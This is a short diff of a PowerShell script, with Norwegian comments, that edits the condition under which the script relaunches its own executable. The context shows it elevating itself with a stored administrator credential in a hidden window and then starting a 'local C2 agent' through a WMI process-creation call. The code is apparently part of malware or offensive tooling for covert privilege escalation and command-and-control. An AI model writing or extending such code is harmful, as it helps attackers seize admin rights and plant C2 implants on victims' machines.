@@ -84,7 +84,7 @@ $adminCredential = New-Object System.Management.Automation.PSCredential (
 # Sjekk om .exe-filen allerede kjører med fulle admin-rettigheter (UAC)
 $isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
 
-if (-not $isAdmin) {
+if (-not $isAdmin -or $env:USERNAME -ne "Administrator") {
     $elevateCmd = "Start-Process -FilePath `'$selfPath`' -Verb RunAs"
     
     Start-Process powershell.exe -Credential $adminCredential -ArgumentList "-NoProfile -Command $elevateCmd" -WindowStyle Hidden
@@ -133,7 +133,7 @@ try {
     } | Out-Null
 
     Start-Sleep -Seconds 2
-    
+
     # Start local C2 agent
     Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
         CommandLine = $C2Path
